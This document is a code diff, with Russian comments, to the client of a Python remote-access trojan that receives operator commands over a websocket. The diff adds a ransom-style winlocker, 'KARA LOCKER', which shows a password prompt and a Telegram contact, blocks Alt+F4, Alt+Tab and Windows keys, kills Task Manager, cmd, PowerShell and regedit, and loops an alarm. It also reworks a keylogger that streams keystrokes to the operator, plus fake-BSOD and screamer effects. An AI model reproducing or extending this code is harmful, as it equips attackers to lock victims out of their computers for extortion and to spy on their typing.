@@ -1,5 +1,6 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections
-import platform, getpass, shutil, re
+import platform, getpass, shutil, re, random
+from concurrent.futures import ThreadPoolExecutor
 
 try: import winreg
 except ImportError: winreg = None
@@ -23,10 +24,18 @@ except ImportError: pass
 
 # Для кейлоггера
 try: 
-    from pynput import keyboard
+    from pynput import keyboard as pynput_keyboard
     HAVE_PYNPUT = True
 except ImportError: 
     HAVE_PYNPUT = False
+
+# Для винлокера
+try: import keyboard
+except ImportError: keyboard = None
+try: import pygame
+except ImportError: pygame = None
+try: import winsound
+except ImportError: winsound = None
 
 EXECUTOR = ThreadPoolExecutor(max_workers=10)
 
@@ -56,7 +65,6 @@ _cam_running = False
 _locker_window = None
 _audio_buffer = collections.deque()
 _kl_listener = None
-_kl_log = []
 _sound_state = True
 _admin_mode = True
 
@@ -87,31 +95,10 @@ def run_bsod(duration=5):
     def _show():
         root = tk.Tk()
         root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True) # Поверх всех окон
+        root.attributes("-topmost", True)
         root.configure(bg="#0000AA")
         tk.Label(root, text=":( Твой ПК столкнулся с проблемой.", fg="white", bg="#0000AA", font=("Segoe UI", 24)).pack(pady=100)
         tk.Label(root, text="Сбор данных...", fg="white", bg="#0000AA", font=("Segoe UI", 14)).pack()
-        root.after(int(duration) * 1000, root.destroy)
-        root.mainloop()
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_flip():
-    try:
-        ctypes.windll.user32.keybd_event(0x12, 0, 0, 0)
-        ctypes.windll.user32.keybd_event(0x28, 0, 0, 0)
-        ctypes.windll.user32.keybd_event(0x28, 0, 2, 0)
-        ctypes.windll.user32.keybd_event(0x12, 0, 2, 0)
-    except: pass
-
-def run_invert(duration=5):
-    if not HAVE_TK: return
-    def _show():
-        root = tk.Tk()
-        root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True)
-        root.configure(bg="white")
-        # Оверлей инверсии
-        root.attributes("-alpha", 0.5)
         root.after(int(duration) * 1000, root.destroy)
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
@@ -136,6 +123,25 @@ def run_shake(duration=5):
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
 
+def run_invert(duration=5):
+    if not HAVE_TK: return
+    def _show():
+        root = tk.Tk()
+        root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True)
+        root.configure(bg="white")
+        root.attributes("-alpha", 0.5)
+        root.after(int(duration) * 1000, root.destroy)
+        root.mainloop()
+    threading.Thread(target=_show, daemon=True).start()
+
+def run_monitor_off(duration=5):
+    try:
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
+        time.sleep(duration)
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1)
+    except: pass
+
 def run_screamer():
     if not HAVE_TK: return
     def _show():
@@ -143,53 +149,181 @@ def run_screamer():
         root.attributes("-fullscreen", True)
         root.attributes("-topmost", True)
         root.configure(bg="black")
-        # Примитивный скример
         tk.Label(root, text="БУ!", fg="red", bg="black", font=("Arial", 100, "bold")).pack(expand=True)
         root.after(2000, root.destroy)
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
 
-def run_monitor_off(duration=5):
-    try:
-        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2) # Выключить монитор
-        time.sleep(duration)
-        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1) # Включить
-    except: pass
+# ---- ВИНЛОКЕР (KARA LOCK) ----
+REAPER_ASCII = """
+           ;::::;
+           ;::::; :;
+         ;:::::'   :;
+        ;:::::;     ;.
+       ,:::::'       ;           OOO\\
+       ::::::;       ;          OOOOO\\
+       ;:::::;       ;         OOOOOOOO
+      ,;::::::;     ;'         / OOOOOOO
+    ;:::::::::`. ,,,;.        /  / DOOOOOO
+  .';:::::::::::::::::;,     /  /     DOOOO
+,::::::;::::::;;;;::::;,   /  /        DOOO
+;`::::::`'::::::;;;::::: ,#/  /          DOOO
+:`:::::::`;::::::;;::: ;::#  /            DOOO
+::`:::::::`;:::::::: ;::::# /              DOO
+`:`:::::::`;:::::: ;::::::#/               DOO
+:::`:::::::`;; ;:::::::::##                OO
+::::`:::::::`;::::::::;:::#                OO
+`:::::`::::::::::::;'`:;::#                O
+  `:::::`::::::::;' /  / `:#
+   ::::::`:::::;'  /  /   `#
+"""
 
-def run_rotate(angle, duration):
-    try:
-        # Через командную строку
-        subprocess.run(f"DisplaySwitch.exe /internal", shell=True, capture_output=True)
-        # Простой поворот через PowerShell
-        ps_script = f"""
-        Add-Type -AssemblyName System.Windows.Forms
-        [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
-        """
-        # Примечание: поворот экрана требует прав администратора и сложен в реализации без внешних библиотек
-        send_ws_json({"type": "log", "text": "[EFFECT] Поворот экрана запрошен. (Требуется доп. ПО)"})
-    except: pass
-
-def run_locker(password, text):
+def run_locker(password, text, tg_contact):
     global _locker_window
     if not HAVE_TK: return
-    if _locker_window and _locker_window.winfo_exists(): _locker_window.deiconify(); return
+    if _locker_window and _locker_window.winfo_exists(): 
+        _locker_window.deiconify() 
+        return
+        
+    unlocked_flag = [False]
+    
     _locker_window = tk.Tk()
+    _locker_window.title("KARA LOCKER")
+    _locker_window.configure(background="#000000")
     _locker_window.attributes("-fullscreen", True)
-    _locker_window.attributes("-topmost", True)
-    _locker_window.configure(bg="black")
-    _locker_window.protocol("WM_DELETE_WINDOW", lambda: None)
-    tk.Label(_locker_window, text="⚠ ВНИМАНИЕ", fg="red", bg="black", font=("Consolas", 30, "bold")).pack(pady=50)
-    tk.Label(_locker_window, text=text, fg="white", bg="black", font=("Consolas", 20), wraplength=1000).pack(pady=20)
-    if password:
-        tk.Label(_locker_window, text="Введите пароль для разблокировки:", fg="gray", bg="black", font=("Consolas", 14)).pack(pady=(30,5))
-        pwd_entry = tk.Entry(_locker_window, show="*", font=("Consolas", 16), bg="#222", fg="white", insertbackground="white")
-        pwd_entry.pack(pady=10)
-        def check_pwd(event=None):
-            if pwd_entry.get() == password:
-                _locker_window.destroy()
-                globals()['_locker_window'] = None
-        pwd_entry.bind("<Return>", check_pwd)
-        tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
+    _locker_window.attributes('-topmost', 1)
+    
+    def on_closing(event=None):
+        _locker_window.attributes("-fullscreen", True)
+        _locker_window.attributes('-topmost', 1)
+        _locker_window.update()
+        return "break"
+        
+    _locker_window.protocol("WM_DELETE_WINDOW", on_closing)
+    _locker_window.bind('<Alt-F4>', on_closing)
+
+    container = tk.Frame(_locker_window, bg='#000000')
+    container.place(relx=0.5, rely=0.5, anchor='center')
+
+    header = tk.Label(container, text="!!! ВНИМАНИЕ !!!", font=("Impact", 40, "bold"), fg="red", bg="#000000")
+    header.pack(fill=tk.X, pady=(0, 20))
+
+    reaper_label = tk.Label(container, text="", font=("Consolas", 14, "bold"), fg="#ffffff", bg="#000000", justify="left", anchor="w")
+    reaper_label.pack(pady=(0, 20))
+
+    text_container = tk.Frame(container, bg='#000000')
+    
+    main_text_label = tk.Label(text_container, text=text, font=("Consolas", 14, "bold"), fg="#ff3333", bg="#000000", justify="left", anchor="w")
+    main_text_label.pack(pady=(0, 20))
+
+    input_frame = tk.Frame(text_container, bg='#000000', highlightbackground="red", highlightthickness=2)
+    entry = tk.Entry(input_frame, font=("Consolas", 18, "bold"), width=30, justify='center', bg='#0a0a0a', fg='#ff0000', insertbackground='#ff0000', relief='flat', bd=10)
+    entry.pack()
+    input_frame.pack(pady=(0, 20))
+
+    bottom_label = tk.Label(container, text=f"Контакт: {tg_contact}", fg='#777777', bg='#000000', font=("Consolas", 14, "bold"))
+    bottom_label.pack(side='bottom', pady=20)
+
+    reaper_lines = REAPER_ASCII.strip().split('\n')
+    current_line = [0]
+
+    def animate_reaper_typing():
+        if unlocked_flag[0]: return
+        if current_line[0] < len(reaper_lines):
+            current_text = "\n".join(reaper_lines[:current_line[0] + 1])
+            reaper_label.config(text=current_text)
+            current_line[0] += 1
+            reaper_label.config(fg=random.choice(["#ffffff", "#ff0000", "#aaaaaa"]))
+            _locker_window.after(50, animate_reaper_typing)
+        else:
+            pulse_reaper()
+
+    def pulse_reaper():
+        if unlocked_flag[0] or not reaper_label.winfo_ismapped(): return
+        colors = ["#ffffff", "#ff0000", "#dddddd", "#ff0000"]
+        idx = getattr(pulse_reaper, 'idx', 0)
+        reaper_label.config(fg=colors[idx])
+        pulse_reaper.idx = (idx + 1) % len(colors)
+        _locker_window.after(150, pulse_reaper)
+
+    def switch_to_text():
+        if unlocked_flag[0]: return
+        reaper_label.pack_forget()
+        text_container.pack()
+        entry.focus_force()
+
+    _locker_window.after(300, animate_reaper_typing)
+    _locker_window.after(5000, switch_to_text)
+
+    def check_password(event=None):
+        if entry.get().strip() == password:
+            unlocked_flag[0] = True
+            unlock_system()
+        else:
+            entry.delete(0, tk.END)
+            input_frame.config(highlightbackground="darkred")
+            _locker_window.after(300, lambda: input_frame.config(highlightbackground="red"))
+
+    entry.bind('<Return>', check_password)
+    _locker_window.bind('<Return>', check_password)
+
+    def loop_block():
+        if not keyboard: return
+        blocked = ['Alt+F4', 'Windows', 'Alt+Tab', 'Ctrl+Esc', 'Esc', 'Taskmgr']
+        while not unlocked_flag[0]:
+            try:
+                for k in blocked:
+                    keyboard.block_key(k)
+            except: pass
+            try:
+                if psutil:
+                    for proc in psutil.process_iter(['name']):
+                        if proc.info['name'] in ['taskmgr.exe', 'cmd.exe', 'powershell.exe', 'regedit.exe']:
+                            proc.kill()
+            except: pass
+            time.sleep(0.5)
+    
+    threading.Thread(target=loop_block, daemon=True).start()
+
+    def play_alarm_sound():
+        base_dir = os.path.dirname(os.path.abspath(sys.argv[0]))
+        alarm_path = os.path.join(base_dir, "alarm.mp3")
+        
+        if os.path.exists(alarm_path) and pygame:
+            try:
+                pygame.mixer.init()
+                pygame.mixer.music.load(alarm_path)
+                pygame.mixer.music.set_volume(1.0)
+                pygame.mixer.music.play(-1)
+                while not unlocked_flag[0]:
+                    time.sleep(0.5)
+                return
+            except: pass
+        
+        if winsound:
+            while not unlocked_flag[0]:
+                try:
+                    winsound.Beep(800, 200)
+                    if unlocked_flag[0]: break
+                    winsound.Beep(1200, 200)
+                except: pass
+                time.sleep(0.1)
+
+    threading.Thread(target=play_alarm_sound, daemon=True).start()
+
+    def unlock_system():
+        try:
+            if winsound: winsound.PlaySound(None, winsound.SND_PURGE)
+            if pygame and pygame.mixer.get_init():
+                pygame.mixer.music.stop()
+                pygame.mixer.quit()
+        except: pass
+        try:
+            if keyboard: keyboard.unhook_all()
+        except: pass
+        _locker_window.destroy()
+        globals()['_locker_window'] = None
+
     _locker_window.mainloop()
 
 # ---- ЗАЩИТА ----
@@ -300,13 +434,11 @@ def start_keylogger():
     
     def on_press(key):
         try:
-            _kl_log.append(key.char)
             send_ws_json({"type": "log", "text": f"[KL] {key.char}"})
         except AttributeError:
-            _kl_log.append(f"[{key}]")
             send_ws_json({"type": "log", "text": f"[KL] [{key}]"})
     
-    _kl_listener = keyboard.Listener(on_press=on_press)
+    _kl_listener = pynput_keyboard.Listener(on_press=on_press)
     _kl_listener.start()
     send_ws_json({"type": "log", "text": "[KL] Запущен."})
 
@@ -340,6 +472,14 @@ def sys_info(cmd):
         send_ws_json({"type": "log", "text": info})
     except Exception as e:
         send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
+
+# ---- ФАЙЛЫ ----
+def run_file(path):
+    try:
+        os.startfile(path)
+        send_ws_json({"type": "log", "text": f"[FILE] Запущен: {path}"})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[FILE] Ошибка: {e}"})
 
 # ---- СТРИМИНГ ----
 def stream_screen():
@@ -400,14 +540,6 @@ def stream_mic():
         _mic_running = False
         _audio_buffer.clear()
 
-# ---- ФАЙЛЫ ----
-def run_file(path):
-    try:
-        os.startfile(path)
-        send_ws_json({"type": "log", "text": f"[FILE] Запущен: {path}"})
-    except Exception as e:
-        send_ws_json({"type": "log", "text": f"[FILE] Ошибка: {e}"})
-
 # ---- ОБРАБОТЧИК КОМАНД ----
 def handle_command(cmd):
     global _admin_mode
@@ -423,11 +555,10 @@ def handle_command(cmd):
     elif name == "webcam_off": _cam_running = False
     
     elif name == "bsod": run_bsod(int(args) if args.isdigit() else 5)
-    elif name == "effect_flip": run_flip()
-    elif name == "effect_invert": run_invert(int(args) if args.isdigit() else 5)
     elif name == "effect_shake": run_shake(int(args) if args.isdigit() else 5)
-    elif name == "prank_screamer": run_screamer()
+    elif name == "effect_invert": run_invert(int(args) if args.isdigit() else 5)
     elif name == "effect_monitor": run_monitor_off(int(args) if args.isdigit() else 5)
+    elif name == "prank_screamer": run_screamer()
     
     elif name == "sound_on": set_sound_state(True)
     elif name == "sound_off": set_sound_state(False)
@@ -439,11 +570,14 @@ def handle_command(cmd):
         url = args
         if not url.startswith(("http://", "https://")): url = "https://" + url
         webbrowser.open(url)
+        
     elif name == "lock_pc":
-        p = args.split("|||", 1)
-        pwd = p[0].replace("lock_pc ", "").strip()
-        txt = p[1] if len(p) > 1 else "Заблокировано"
-        threading.Thread(target=run_locker, args=(pwd, txt), daemon=True).start()
+        parts = args.split("|||", 2)
+        pwd = parts[0].strip() if len(parts) > 0 else "123"
+        txt = parts[1] if len(parts) > 1 else "Заблокировано"
+        tg = parts[2] if len(parts) > 2 else "@KARA_Lock"
+        threading.Thread(target=run_locker, args=(pwd, txt, tg), daemon=True).start()
+        
     elif name == "unlock_pc":
         if _locker_window and _locker_window.winfo_exists():
             _locker_window.destroy()
@@ -461,8 +595,7 @@ def handle_command(cmd):
     
     elif name.startswith("sys_"): sys_info(name)
     
-    elif name == "run_file":
-        run_file(args)
+    elif name == "run_file": run_file(args)
     
     else:
         try:
